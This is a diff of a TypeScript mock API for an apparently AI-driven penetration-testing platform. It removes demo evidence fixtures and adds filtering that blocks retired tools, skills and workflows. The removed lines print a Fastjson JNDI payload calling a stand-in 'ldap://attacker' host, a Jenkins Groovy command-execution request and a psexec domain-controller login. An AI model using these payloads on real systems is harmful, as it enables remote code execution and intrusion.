@@ -9,6 +9,7 @@ import {
   isCompanyScopeKind,
   normalizeCompanyScopeValue,
 } from "../company-scope";
+import { isRetiredCatalogName, isRetiredCatalogTool, isRetiredCatalogWorkflow } from "../retired-catalog";
 import type {
   Activity,
   ArchiveBatchItem,
@@ -22,6 +23,7 @@ import type {
   FindingTraffic,
   FindingTrafficBinding,
   IntentAsset,
+  MCPServer,
   NotificationFilter,
   ScopeRow,
   Task,
@@ -97,17 +99,12 @@ const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
   ],
   "f-2": [
     { traffic_id: "x-8", role: "baseline", note: "Own order id=1001, as a normal baseline." },
-    { traffic_id: "x-9", role: "proof", note: "Changing id=1002 reads another user's order without authorization." },
+    {
+      traffic_id: "x-9",
+      role: "proof",
+      note: "A second test account observes the synthetic order without an ownership check.",
+    },
   ],
-  "f-12": [
-    { traffic_id: "x-15", role: "proof", note: "Fastjson @type JNDI payload that triggers a callback." },
-    { traffic_id: "x-16", role: "verification", note: "A second request confirms command execution landed." },
-  ],
-  "f-15": [
-    { traffic_id: "x-17", role: "baseline", note: "The Jenkins Script Console is reachable without authorization." },
-    { traffic_id: "x-18", role: "proof", note: "scriptText executes a Groovy command and returns SYSTEM." },
-  ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec logs into the domain controller DC01 as svc_deploy." }],
 };
 
 // The demo uses fixed message bodies to avoid blank Request/Response panes in the detail page.
@@ -119,16 +116,8 @@ const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
   "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
   "x-9": {
     req: "",
-    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Chaoyang, Beijing ****","phone":"138****6021"}',
+    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"fixture":true}',
   },
-  "x-15": {
-    req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
-    resp: '{"status":"error","message":"internal server error"}',
-  },
-  "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
-  "x-17": { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
-  "x-18": { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
-  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
 };
 
 // Runtime state: finding id → binding list (add/remove/reorder, in-memory in the demo). Initialized from the seed on first access.
@@ -1025,6 +1014,64 @@ function normalizedTemplateName(value: unknown): string {
     .join(" ");
 }
 
+function isRetiredTemplate(name: string, description: string, goal: string, rules: unknown): boolean {
+  if ([name, description, goal].some(isRetiredCatalogWorkflow)) return true;
+  return (
+    Array.isArray(rules) &&
+    rules.some(
+      (rule) =>
+        rule?.enabled === true &&
+        rule.action === "allow" &&
+        [rule.pattern, rule.note].some((value) => typeof value === "string" && isRetiredCatalogWorkflow(value)),
+    )
+  );
+}
+
+function isRetiredSkill(name: string): boolean {
+  const skill = D.skills.find((item) => item.name === name);
+  return isRetiredCatalogName(name) || isRetiredCatalogWorkflow(skill?.description ?? "");
+}
+
+function retiredExecutable(command: unknown): boolean {
+  if (typeof command !== "string") return false;
+  const executable = command.trim().replaceAll("\\", "/").split("/").filter(Boolean).at(-1) ?? "";
+  return isRetiredCatalogTool(executable);
+}
+
+function isRetiredCustomTool(key: string, description: string, exec: unknown, schema: unknown): boolean {
+  const command = exec !== null && typeof exec === "object" && "command" in exec ? exec.command : undefined;
+  const executable = typeof command === "string" ? command.trim().split(/\s+/, 1)[0] : undefined;
+  return (
+    retiredExecutable(executable) ||
+    isRetiredCatalogTool(key, description, JSON.stringify(exec)) ||
+    isRetiredCatalogWorkflow(JSON.stringify(schema) ?? "")
+  );
+}
+
+function isRetiredMCP({ name, command, args }: Pick<MCPServer, "name" | "command" | "args">): boolean {
+  return retiredExecutable(command) || isRetiredCatalogTool(name, command, JSON.stringify(args));
+}
+
+function isRetiredMCPId(id: number): boolean {
+  const server = D.mcpServers.find((item) => item.id === id);
+  return server !== undefined && isRetiredMCP(server);
+}
+
+function activeAgentDetail(key: string) {
+  const detail = D.agentDetail(key);
+  detail.visibility.mcp = detail.visibility.mcp.filter((id) => !isRetiredMCPId(id));
+  detail.visibility.skill = detail.visibility.skill.filter((name) => !isRetiredSkill(name));
+  return detail;
+}
+
+function mockSkillRouteName(segment: string): string {
+  try {
+    return decodeURIComponent(segment);
+  } catch {
+    throw new ApiError("invalid skill name", 400);
+  }
+}
+
 function parseBody(body?: BodyInit | null): Record<string, unknown> {
   if (typeof body !== "string") return {};
   try {
@@ -1357,13 +1404,22 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     task.category_name = category?.name;
     return task;
   }
-  if (path === "/task-templates" && m === "GET") return { templates: mockTaskTemplates };
+  if (path === "/task-templates" && m === "GET") {
+    return {
+      templates: mockTaskTemplates.filter(
+        ({ name, description, goal, intercept_rules }) => !isRetiredTemplate(name, description, goal, intercept_rules),
+      ),
+    };
+  }
   if (path === "/task-templates" && m === "POST") {
     const now = new Date().toISOString();
     const name = normalizedTemplateName(b.name);
     const description = String(b.description ?? "").trim();
     const goal = String(b.goal ?? "").trim();
     if (!name || !description || !goal) throw new Error("fill in the template name, description and goal");
+    if (isRetiredTemplate(name, description, goal, b.intercept_rules)) {
+      throw new ApiError("template references a retired workflow", 400);
+    }
     if (
       mockTaskTemplates.some((template) => normalizedTemplateName(template.name).toLowerCase() === name.toLowerCase())
     ) {
@@ -1377,6 +1433,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       goal,
       created_at: now,
       updated_at: now,
+      ...(Array.isArray(b.intercept_rules) ? { intercept_rules: b.intercept_rules } : {}),
     };
     mockTaskTemplates.unshift(created);
     return created;
@@ -1388,6 +1445,10 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     const description = typeof b.description === "string" ? b.description.trim() : template.description;
     const goal = typeof b.goal === "string" ? b.goal.trim() : template.goal;
     if (!name || !description || !goal) throw new Error("fill in the template name, description and goal");
+    const rules = Array.isArray(b.intercept_rules) ? b.intercept_rules : template.intercept_rules;
+    if (isRetiredTemplate(name, description, goal, rules)) {
+      throw new ApiError("template references a retired workflow", 400);
+    }
     if (
       mockTaskTemplates.some(
         (item) => item.id !== template.id && normalizedTemplateName(item.name).toLowerCase() === name.toLowerCase(),
@@ -1398,6 +1459,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     template.name = name;
     template.description = description;
     template.goal = goal;
+    if (rules !== undefined) template.intercept_rules = rules;
     template.updated_at = new Date().toISOString();
     mockTaskTemplates.sort((a, b) => b.updated_at.localeCompare(a.updated_at) || b.id - a.id);
     return template;
@@ -1894,8 +1956,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       mappings = [
         {
           intentID: "i3",
-          assetID: 6,
-          summary: "The admin feature enumeration intent was selected from the preceding subdomain finding",
+          assetID: 17,
+          summary: "The public entry-point metadata review follows the preceding subdomain observation",
         },
         { intentID: "i5", assetID: 3, summary: "The order API testing intent was selected from the API task goal" },
       ];
@@ -2482,13 +2544,25 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       builtin: false,
       enabled: true,
     };
-  if (seg[0] === "agents" && seg.length === 2 && m === "GET") return D.agentDetail(seg[1]);
+  if (seg[0] === "agents" && seg.length === 2 && m === "GET") return activeAgentDetail(seg[1]);
   if (seg[0] === "agents" && seg[2] === "triggers" && m === "GET") return { triggers: [] };
   if (seg[0] === "agents" && seg[2] === "prompts") return { versions: D.agentDetail(seg[1]).versions };
   if (seg[0] === "agents" && seg[2] === "variables") return { variables: D.agentDetail(seg[1]).variables };
   if (seg[0] === "agents" && seg[2] === "prompt" && seg[3] === "preview")
     return { rendered: String(b.template ?? "").replace(/\{\{\.(\w+)\}\}/g, "«$1»") };
-  if (seg[0] === "agents" && seg[2] === "visibility" && m === "GET") return D.agentDetail(seg[1]).visibility;
+  if (seg[0] === "agents" && seg[2] === "visibility") {
+    if (m === "GET") return activeAgentDetail(seg[1]).visibility;
+    if (m === "PUT" && Array.isArray(b.mcp) && b.mcp.some((id) => isRetiredMCPId(Number(id)))) {
+      throw new ApiError("retired tool is not available in the catalog", 400);
+    }
+    if (
+      m === "PUT" &&
+      Array.isArray(b.skill) &&
+      b.skill.some((name) => typeof name === "string" && isRetiredSkill(name))
+    ) {
+      throw new ApiError("skill is retired from the product catalog", 400);
+    }
+  }
 
   // ── conversations ──
   if (path === "/conversations" && m === "GET") {
@@ -2574,15 +2648,53 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
 
   // ── tools ──
-  if (path === "/tools" && m === "GET") return { tools: D.tools };
-  if (path === "/tools/custom" && m === "POST") return { key: String(b.key ?? "custom-tool") };
-  if (path === "/tools/custom/test") return { output: "(demo) Sample tool execution output.", is_error: false };
+  if (path === "/tools" && m === "GET") {
+    return {
+      tools: D.tools.filter(({ key, description, exec, schema }) => !isRetiredCustomTool(key, description, exec, schema)),
+    };
+  }
+  if (seg[0] === "tools" && seg[1] === "custom" && (m === "POST" || m === "PUT" || m === "PATCH")) {
+    const key = String(b.key ?? (seg[2] === "test" ? "custom-tool" : seg[2] ?? "custom-tool"));
+    const stored = D.tools.find((item) => item.key === key && !item.system);
+    if (
+      isRetiredCustomTool(key, String(b.description ?? ""), b.exec, b.schema) ||
+      (seg[2] === "test" && stored && isRetiredCustomTool(stored.key, stored.description, stored.exec, stored.schema))
+    ) {
+      throw new ApiError("retired tool is not available in the catalog", 400);
+    }
+    if (seg[2] === "test") return { output: "(demo) Sample tool execution output.", is_error: false };
+    if (m === "POST") return { key };
+  }
 
   // ── mcp ──
-  if (path === "/mcp" && m === "GET") return { servers: D.mcpServers };
-  if (path === "/mcp" && m === "POST") return { id: 3 };
-  if (seg[0] === "mcp" && seg[2] === "tools") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
-  if (seg[0] === "mcp" && seg[2] === "refresh") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
+  if (path === "/mcp" && m === "GET") {
+    return {
+      servers: D.mcpServers
+        .filter((server) => !isRetiredMCP(server))
+        .map((server) => ({
+          ...server,
+          tools: server.tools?.filter((name) => {
+            const tool = D.mcpToolsById[server.id]?.find((item) => item.name === name);
+            return !isRetiredCatalogTool(name, tool?.description);
+          }),
+        })),
+    };
+  }
+  if (path === "/mcp" && m === "POST") {
+    const name = String(b.name ?? "");
+    const command = typeof b.command === "string" ? b.command : undefined;
+    const args = Array.isArray(b.args) ? b.args : [];
+    if (isRetiredMCP({ name, command, args })) throw new ApiError("retired tool is not available in the catalog", 400);
+    return { id: 3 };
+  }
+  if (seg[0] === "mcp" && (seg[2] === "tools" || seg[2] === "refresh")) {
+    if (isRetiredMCPId(Number(seg[1]))) {
+      if (seg[2] === "refresh") throw new ApiError("MCP does not exist", 404);
+      return { tools: [] };
+    }
+    const tools = D.mcpToolsById[Number(seg[1])] ?? [];
+    return { tools: tools.filter(({ name, description }) => !isRetiredCatalogTool(name, description)) };
+  }
   if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE") return { deleted: Number(seg[1]) };
 
   // ── scopesentry (demo: not configured) ──
@@ -2593,10 +2705,33 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/sync/scopesentry/sync") return { synced: {}, companies: null, warnings: null, errors: null };
 
   // ── skills ──
-  if (path === "/skills" && m === "GET") return { skills: D.skills };
-  if (path === "/skills/missing") return { missing: D.missingSkills };
-  if (seg[0] === "skills" && seg[2] === "usage") return { calls: D.skillCalls };
-  if (path === "/skills" && m === "POST") return { name: String(b.name ?? "new-skill") };
+  if (path === "/skills" && m === "GET") return { skills: D.skills.filter((skill) => !isRetiredSkill(skill.name)) };
+  if (path === "/skills/missing") return { missing: D.missingSkills.filter(({ skill }) => !isRetiredSkill(skill)) };
+  if (path === "/skills" && m === "POST") {
+    const name = String(b.name ?? "new-skill");
+    if (
+      isRetiredSkill(name) ||
+      [b.description, b.instructions].some((value) => typeof value === "string" && isRetiredCatalogWorkflow(value))
+    ) {
+      throw new ApiError("skill is retired from the product catalog", 400);
+    }
+    return { name };
+  }
+  if (seg[0] === "skills" && seg[1]) {
+    const name = mockSkillRouteName(seg[1]);
+    // Historical usage remains a read-only surface, not a way to load a skill.
+    if (m === "GET" && seg[2] === "usage") return { calls: isRetiredSkill(name) ? [] : D.skillCalls };
+    if (seg.length >= 3 && isRetiredSkill(name)) {
+      if (m === "GET") throw new ApiError("skill not found", 404);
+      throw new ApiError("skill is retired from the product catalog", 400);
+    }
+    let docs: unknown;
+    if (seg[2] === "meta") docs = b.description;
+    else if (seg[2] === "files" && seg[3] === "SKILL.md") docs = b.content;
+    if (m === "PUT" && typeof docs === "string" && isRetiredCatalogWorkflow(docs)) {
+      throw new ApiError("skill is retired from the product catalog", 400);
+    }
+  }
   if (seg[0] === "skills" && seg[2] === "files" && seg.length === 3) return { files: ["SKILL.md"] };
   if (seg[0] === "skills" && seg[2] === "files" && seg.length >= 4)
     return {
@@ -2605,6 +2740,29 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
 
   // ── visibility ──
+  if (
+    path === "/visibility/toggle" &&
+    m === "POST" &&
+    b.kind === "mcp" &&
+    b.visible === true &&
+    isRetiredMCPId(Number(b.resource_id))
+  ) {
+    throw new ApiError("retired tool is not available in the catalog", 400);
+  }
+  if (seg[0] === "visibility" && seg[1] === "skill") {
+    if (m === "GET" && seg[2] && isRetiredSkill(mockSkillRouteName(seg[2]))) {
+      throw new ApiError("skill not found", 404);
+    }
+    if (
+      m === "POST" &&
+      seg[2] === "toggle" &&
+      b.visible === true &&
+      typeof b.skill_name === "string" &&
+      isRetiredSkill(b.skill_name)
+    ) {
+      throw new ApiError("skill is retired from the product catalog", 400);
+    }
+  }
   if (seg[0] === "visibility" && m === "GET") return { agents: [] };
 
   // ── intercept ──
